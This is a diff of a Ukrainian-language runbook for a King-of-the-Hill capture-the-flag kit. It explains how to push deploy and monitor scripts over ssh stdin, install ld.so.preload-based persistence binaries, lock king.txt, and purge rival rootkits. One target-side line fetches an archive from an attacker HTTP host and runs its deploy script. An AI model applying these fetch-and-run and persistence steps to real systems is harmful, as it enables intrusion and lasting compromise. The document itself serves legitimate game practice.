@@ -28,27 +28,86 @@
 | `kothscan.sh` | так | — | — (сам ходить на ціль по ssh) |
 | `summarize.sh` | так | — | — |
 | **`deploy.sh`** | — | так | **так** |
-| **`kothmon.sh`** | — | так | **так** |
+| **`kothmon.sh`** | так | так | **так** |
 | `kingd`, `kingguard.so` | — | так | бінарники: tar через ssh |
 | `kgremove`, `procscan` | — | так | те саме |
 
-Операційні (ті, що торкаються цілі) — тільки два скрипти: `deploy.sh` і
-`kothmon.sh`. Обидва приймають себе по stdin:
+Операційних скриптів, що торкаються цілі, рівно два: **`deploy.sh`** і
+**`kothmon.sh`**. Обидва приймають себе по stdin — на цілі не створюється
+жодного зайвого файлу.
+
+### Дві форми запуску (перевірено обидві)
 
 ```bash
-# [KALI] нічого не копіюючи на ціль
-ssh -T root@10.0.<G>0.10 'bash -s -- -t mohyla' < deploy.sh
-ssh -T root@10.0.<G>0.10 'bash -s -- -l 1 -o -'  < kothmon.sh
-ssh -T root@10.0.<G>0.10 'bash -s'               < kothmon.sh   # живий дашборд
+# [KALI] скорочення, щоб не писати IP щоразу
+T=root@$(./teamenv.sh --target-only)     # напр. root@10.0.50.10
 ```
 
-Бінарники (`kingd`, `kgremove`, `procscan`, `kingguard.so`) мусять лежати на
-цілі — вони працюють із `/proc` і `ld.so.preload` цілі, ззовні їх не замінити.
-Доставляються одним tar-пайпом, без scp:
+**Форма A — без аргументів** (працює, але параметри не передати):
+
+```bash
+ssh -T "$T" < deploy.sh          # тег за замовчуванням: mohyla
+```
+
+Віддалена сторона запускає скрипт як login-shell. `deploy.sh` візьме дефолт
+(`mohyla`, preload, 100 мс) — цього достатньо в більшості випадків.
+
+> ⚠ **`kothmon.sh` формою A запускати не можна**: без `-l 1` він стартує живий
+> дашборд (нескінченний цикл оновлення) і ssh-виклик просто висить.
+> Для нього завжди форма B з `-l 1 -o -`, або явний живий режим — свідомо.
+
+**Форма B — з аргументами** (єдиний спосіб передати прапорці):
+
+```bash
+ssh -T "$T" 'bash -s -- -t mohyla'              < deploy.sh
+ssh -T "$T" 'bash -s -- --no-preload'           < deploy.sh
+ssh -T "$T" 'bash -s -- --interval 50 --ro'     < deploy.sh
+ssh -T "$T" 'bash -s -- -l 1 -o - -t mohyla'    < kothmon.sh   # один знімок
+ssh -T "$T" 'bash -s'                           < kothmon.sh   # дашборд
+```
+
+`--` перед аргументами **обов'язковий**: без нього `bash -s` з'їсть `-t`
+як власний прапорець.
+
+> ⚠ Порядок опцій ssh: `ssh -T "$T"`, а не `ssh "$T" -T`. Друге часто працює,
+> але частина версій ssh вважає все після хоста віддаленою командою.
+
+### Бінарники: один раз на ціль
+
+`< deploy.sh` везе **лише сам скрипт**. `kingd`, `kingguard.so`, `kgremove`,
+`procscan` мусять уже лежати в `/root/.kc` — вони працюють із `/proc` і
+`ld.so.preload` цілі, ззовні їх не замінити. Без них `deploy.sh` чесно скаже:
+
+```
+deploy: немає: kingd kingguard.so kgremove procscan
+  По stdin скрипт приносить тільки себе.
+```
+
+Доставка одним tar-пайпом (без scp):
 
 ```bash
 tar -C ~/ctf/kothkit -czf - kingd kingguard.so kgremove procscan \
-  | ssh -T root@10.0.<G>0.10 'mkdir -p /root/.kc && tar -C /root/.kc -xzf -'
+  | ssh -T "$T" 'mkdir -p /root/.kc && tar -C /root/.kc -xzf -'
+```
+
+### Повний цикл етапу — 4 команди
+
+```bash
+# [KALI]
+T=root@$(./teamenv.sh --target-only)
+
+# 1. раз на ціль: бінарники
+tar -C ~/ctf/kothkit -czf - kingd kingguard.so kgremove procscan \
+  | ssh -T "$T" 'mkdir -p /root/.kc && tar -C /root/.kc -xzf -'
+
+# 2. взяти гору
+ssh -T "$T" < deploy.sh
+
+# 3. перевірити, що гора наша
+ssh -T "$T" < kothmon.sh | grep -A1 '## king'
+
+# 4. тримати: дашборд в одному вікні, скан/патч в іншому
+ssh -T "$T" < kothmon.sh
 ```
 
 ---
@@ -185,7 +244,10 @@ python3 -c 'import pty; pty.spawn("/bin/bash")'
 
 ### 2.1 Доставити kit на ціль
 
-Найшвидше — з Kali по http:
+Два способи. **Основний — ssh по stdin** (нижче): на цілі не лишається нічого,
+крім того, що ставить сам kit. Http-варіант лишає ще й `.tgz` у `/root/.kc`.
+
+Http-варіант (якщо ssh ще немає):
 
 ```bash
 # [KALI] у теці з kit'ом
@@ -193,16 +255,23 @@ cd ~/ctf/kothkit && tar -czf kit.tgz . && python3 -m http.server 8080
 ```
 
 ```bash
-# [TARGET] одна команда
+# [TARGET] одна команда, якщо є http
 mkdir -p /root/.kc && cd /root/.kc && curl -s http://10.8.<G>.x:8080/kit.tgz | tar -xzf - \
   && bash deploy.sh
 ```
 
-Або без http, якщо вже є ssh:
+Але **основний спосіб — без файлів на цілі**, по ssh зі своєї Kali:
 
 ```bash
 # [KALI]
-tar -C ~/ctf/kothkit -czf - . | ssh root@10.0.<G>0.10 'mkdir -p /root/.kc && tar -C /root/.kc -xzf -'
+T=root@$(./teamenv.sh --target-only)
+
+# 1) бінарники (раз на ціль)
+tar -C ~/ctf/kothkit -czf - kingd kingguard.so kgremove procscan \
+  | ssh -T "$T" 'mkdir -p /root/.kc && tar -C /root/.kc -xzf -'
+
+# 2) сам deploy — скрипт їде по stdin, на диску цілі не лишається
+ssh -T "$T" < ~/ctf/kothkit/deploy.sh
 ```
 
 ### 2.2 Що робить `deploy.sh`
@@ -245,10 +314,14 @@ lsattr /root/king.txt           # --------------e------- (i і a)
 ## 3. Тримати — дашборд
 
 ```bash
-# [TARGET/root] живий екран, оновлення кожні 3 с
-/root/.kc/kothmon.sh -t mohyla
+# [KALI] живий дашборд (працює, доки не натиснеш Ctrl-C)
+ssh -T "$T" 'bash -s -- -t mohyla' < ~/ctf/kothkit/kothmon.sh
 
-# [TARGET/root] один знімок у лог (для cron або після етапу)
+# [KALI] один знімок (зручно для логу або скрипта)
+ssh -T "$T" 'bash -s -- -l 1 -o - -t mohyla' < ~/ctf/kothkit/kothmon.sh
+
+# [TARGET/root] те саме локально, якщо вже сидиш на цілі
+/root/.kc/kothmon.sh -t mohyla
 /root/.kc/kothmon.sh -l 1 -o /root/.kc/mon.log -t mohyla
 ```
 
@@ -445,23 +518,34 @@ kothmon.sh -t mohyla                    # хто вже встиг зайти
 ## 8. Швидка шпаргалка
 
 ```bash
-# взяти гору
-mkdir -p /root/.kc && cd /root/.kc && curl -s http://10.8.<G>.x:8080/kit.tgz | tar -xzf - && bash deploy.sh
+# [KALI] один раз за етап
+T=root@$(~/ctf/kothkit/teamenv.sh --target-only)
 
-# перевірити
-/root/.kc/kingd --status; cat /root/king.txt; lsattr /root/king.txt
+# --- доставити бінарники (раз на ціль) ---
+tar -C ~/ctf/kothkit -czf - kingd kingguard.so kgremove procscan \
+  | ssh -T "$T" 'mkdir -p /root/.kc && tar -C /root/.kc -xzf -'
 
-# дивитись
-/root/.kc/kothmon.sh -t mohyla
+# --- взяти гору ---
+ssh -T "$T" < ~/ctf/kothkit/deploy.sh
+ssh -T "$T" 'bash -s -- --interval 50 --ro' < ~/ctf/kothkit/deploy.sh
 
-# чужий руткіт
-/root/.kc/kgremove --purge; /root/.kc/procscan --compare
+# --- перевірити ---
+ssh -T "$T" 'bash -s -- -l 1 -o - -t mohyla' < ~/ctf/kothkit/kothmon.sh | grep -A2 '## king'
+ssh -T "$T" 'cat /root/king.txt; lsattr /root/king.txt'
 
-# відкат
-/root/.kc/kgremove --purge; kill $(cat /dev/shm/.kc.pid); rm -rf /root/.kc /etc/cron.d/.kc
+# --- тримати (живий екран; ctrl-c щоб вийти) ---
+ssh -T "$T" 'bash -s -- -t mohyla' < ~/ctf/kothkit/kothmon.sh
+
+# --- чужий руткіт ---
+ssh -T "$T" '/root/.kc/kgremove --purge; /root/.kc/procscan --compare'
+
+# --- відкат ---
+ssh -T "$T" '/root/.kc/kgremove --purge; kill $(cat /dev/shm/.kc.pid) 2>/dev/null; \
+             rm -rf /root/.kc /etc/cron.d/.kc; chattr -i -a /root/king.txt'
 ```
 
----
+> `deploy.sh` і `kothmon.sh` є також у `/root/.kc` на цілі — якщо ssh з Kali
+> втрачено, їх можна запускати локально.
 
 ## 9. Якщо щось не працює
 
